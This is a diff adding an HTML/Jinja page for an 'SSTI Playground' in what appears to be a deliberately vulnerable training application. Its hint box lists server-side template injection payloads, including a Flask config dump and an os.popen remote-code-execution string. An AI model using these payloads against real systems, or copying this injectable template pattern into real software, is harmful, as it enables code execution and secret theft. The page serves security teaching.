@@ -1,0 +1,38 @@
+<!DOCTYPE html>
+<html>
+<head><title>SSTI Playground - VulnerableApp</title>
+<style>
+body { font-family: Arial, sans-serif; margin: 0; background: #0f0f23; color: #ccd6f6; }
+.container { max-width: 800px; margin: 0 auto; padding: 30px 20px; }
+h1 { color: #ff6b6b; }
+input[type=text] { width: 70%; padding: 12px; background: #0f0f23; border: 1px solid #2a2a5a; color: #ccd6f6; border-radius: 6px; }
+input[type=submit] { padding: 12px 25px; background: #ff6b6b; color: white; border: none; border-radius: 6px; cursor: pointer; }
+pre { background: #1a1a3e; border: 1px solid #2a2a5a; padding: 20px; border-radius: 8px; overflow-x: auto; margin: 20px 0; }
+.hint { background: #1a2a1a; border: 1px solid #2a4a2a; padding: 15px; border-radius: 8px; font-size: 0.9em; margin: 20px 0; }
+code { color: #ffd93d; }
+a { color: #6bcbff; text-decoration: none; }
+.vuln-note { background: #2a1a1a; border: 1px solid #4a2a2a; padding: 15px; border-radius: 8px; margin: 20px 0; color: #ff6b6b; }
+</style></head>
+<body>
+<div class="container">
+    <h1>⚡ SSTI Playground</h1>
+    <p>Enter a name to render a greeting (Template Injection vulnerability):</p>
+    <form method="GET">
+        <input type="text" name="name" placeholder="Enter name or template code" value="{{ name }}">
+        <input type="submit" value="Render">
+    </form>
+    <div class="hint">
+        💡 <strong>SSTI Payloads to try:</strong><br>
+        <code>{{ 7*7 }}</code> — Math test<br>
+        <code>{{ ''.__class__.__mro__[1].__subclasses__() }}</code> — Object inspection<br>
+        <code>{{ config }}</code> — Flask config dump<br>
+        <code>{{ cycler.__init__.__globals__.os.popen('id').read() }}</code> — RCE
+    </div>
+    {% if output %}
+    <h3>Rendered Output:</h3>
+    <pre>{{ output }}</pre>
+    {% endif %}
+    <p><a href="/dashboard">← Back to Dashboard</a></p>
+</div>
+</body>
+</html>
